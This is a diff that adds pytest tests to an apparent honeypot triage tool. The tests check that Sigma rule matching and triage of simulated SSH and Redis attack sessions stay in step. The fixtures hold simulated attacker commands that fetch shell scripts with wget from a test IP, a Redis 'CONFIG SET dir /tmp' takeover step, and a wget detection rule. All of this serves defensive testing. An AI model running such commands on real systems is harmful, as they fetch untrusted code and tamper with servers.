@@ -266,6 +266,119 @@ def test_rules_match_and_status_commands(tmp_path, loaded):
     assert out["rules"] == {"error": "[rules] max_rules must be a number"}
 
 
+# ---- triage waits for rule matching ----------------------------------------------------------
+
+WGET_SESSIONS = ["session-a", "session-b", "session-c", "session-d", "session-e"]
+
+
+def _wget_sessions() -> list[dict]:
+    """Five closed SSH sessions of five lines each, every one with a wget command."""
+    out: list[dict] = []
+    for i, sid in enumerate(WGET_SESSIONS):
+        out += ssh_session(sid, SRC, [f"wget http://198.51.100.9/{i}.sh"], start=i * 10)
+    return out
+
+
+def _session_matches(reports) -> dict[str, list[str]]:
+    return {r.id: [m.rule_id for m in r.rule_matches]
+            for r in load_records(reports) if r.kind == "session"}
+
+
+def _record_bytes(reports) -> dict[str, bytes]:
+    return {str(p.relative_to(reports)): p.read_bytes()
+            for sub in ("sessions", "campaigns") for p in sorted((reports / sub).glob("*.json"))}
+
+
+def test_a_backlog_over_max_lines_per_run_ends_with_every_match_on_its_record(tmp_path,
+                                                                              loaded):
+    write_log(tmp_path / "events.jsonl", _wget_sessions())
+    config = "[rules]\nenabled = true\nmax_lines_per_run = 12\n"
+    out = _cli(tmp_path, ["run-all"], config)
+    assert out["rules"]["lines"] == 12 and out["rules"]["more_pending"]
+    # Lines 0-11 are matched: sessions a and b whole, c cut. Triage reads no further, and c,
+    # whose closing line it has not read, waits.
+    assert set(_session_matches(tmp_path / "reports")) == {"session-a", "session-b"}
+    assert out["triage"]["held_bytes"] > 0
+    for _ in range(2):
+        out = _cli(tmp_path, ["run-all"], config)
+    assert out["rules"]["lag_bytes"] == 0 and out["triage"]["held_bytes"] == 0
+    assert _session_matches(tmp_path / "reports") == {sid: [WGET_ID] for sid in WGET_SESSIONS}
+    # Once matching and triage are done, another run changes no record.
+    before = _record_bytes(tmp_path / "reports")
+    out = _cli(tmp_path, ["run-all"], config)
+    assert out["rules"]["lines"] == 0 and _record_bytes(tmp_path / "reports") == before
+
+
+def test_a_campaign_the_bound_splits_is_written_once_with_all_its_events(tmp_path, loaded):
+    events = [trap_event("redis", "command", SRC, f"r{i}", minutes=1 + i,
+                         data={"input": "CONFIG SET dir /tmp"}) for i in range(6)]
+    write_log(tmp_path / "events.jsonl", events)
+    config = "[rules]\nenabled = true\nmax_lines_per_run = 3\n"
+    _cli(tmp_path, ["run-all"], config)
+    # Three of its six lines are matched; by the last line read its hour is not over.
+    assert load_records(tmp_path / "reports") == []
+    _cli(tmp_path, ["run-all"], config)
+    (r,) = load_records(tmp_path / "reports")
+    assert [(m.rule_id, m.count) for m in r.rule_matches] == [(REDIS_ID, 6)]
+
+
+def test_a_failed_match_stage_does_not_stop_triage(tmp_path, loaded, monkeypatch, caplog):
+    def broken(*a, **k):
+        raise RuntimeError("synthetic")
+
+    monkeypatch.setattr(rulematch, "run", broken)
+    out = _cli(tmp_path, ["run-all"], "[rules]\nenabled = true\n")
+    assert out["rules"] == {"error": "rule matching failed (RuntimeError)"}
+    assert len(load_records(tmp_path / "reports")) == 1
+    assert "triage is not held" in caplog.text
+
+
+def test_the_first_match_run_starts_where_triage_stands(tmp_path, loaded):
+    _cli(tmp_path, ["run-all"], "")                      # rules off: triage reads the log
+    assert len(load_records(tmp_path / "reports")) == 1
+    # Rules on: matching starts at triage's position, so the old lines (whose record is
+    # written) are not matched again and triage is not held behind them.
+    out = _cli(tmp_path, ["run-all"], "[rules]\nenabled = true\n")
+    size = (tmp_path / "events.jsonl").stat().st_size
+    assert out["rules"]["started_at_triage"] == size and out["rules"]["lines"] == 0
+    assert out["triage"]["held_bytes"] == 0
+
+
+def _cut_wget_rules() -> sigmamatch.SigmaRules:
+    """Three rules that never finish an event within a zero budget."""
+    docs = [{"title": f"w{i}", "id": str(uuid.uuid5(uuid.NAMESPACE_URL, f"held-{i}")),
+             "logsource": {"product": "winnie"},
+             "detection": {"sel": {"command|contains": "wget"}, "condition": "sel"}}
+            for i in range(3)]
+    limits = sigmamatch.Limits(event_time_ms=0)
+    return sigmamatch.SigmaRules([sigmamatch.compile_rules("test-sigma", docs, limits)], limits)
+
+
+@pytest.mark.parametrize("retry_ms, kind", [(5_000, "event"), (0, "incomplete")])
+def test_a_retried_event_s_match_reaches_its_record(tmp_path, retry_ms, kind):
+    log = write_log(tmp_path / "events.jsonl", ssh_session("session-a", SRC, ["wget x"]))
+    state, reports = tmp_path / "state", tmp_path / "reports"
+    settings = RulesSettings(enabled=True,
+                             limits=sigmamatch.Limits(event_time_ms=0, retry_time_ms=retry_ms))
+    reader = MatchReader(rulematch.store_path(state))
+
+    def both():
+        out = rulematch.run(settings, state, log, rules=_cut_wget_rules(), now=LATER)
+        assert "error" not in out, out
+        return out, run_triage(log, reports, None, now=LATER, state_dir=state,
+                               rule_matches=reader,
+                               end_offset=rulematch.triage_bound(state, log))
+
+    out, tri = both()
+    # Every line was cut short and queued: triage reads none of them yet.
+    assert out["queued"] == out["lines"] and tri["held_bytes"] > 0
+    assert load_records(reports) == []
+    out, tri = both()
+    assert out["retried"] == 5 and out["pending"] == 0
+    (r,) = load_records(reports)
+    assert {m.kind for m in r.rule_matches} == {kind} and tri["held_bytes"] == 0
+
+
 def test_the_window_bounds_the_source_lookup(tmp_path):
     events = redis_takeover()
     reader = _store(tmp_path, events)
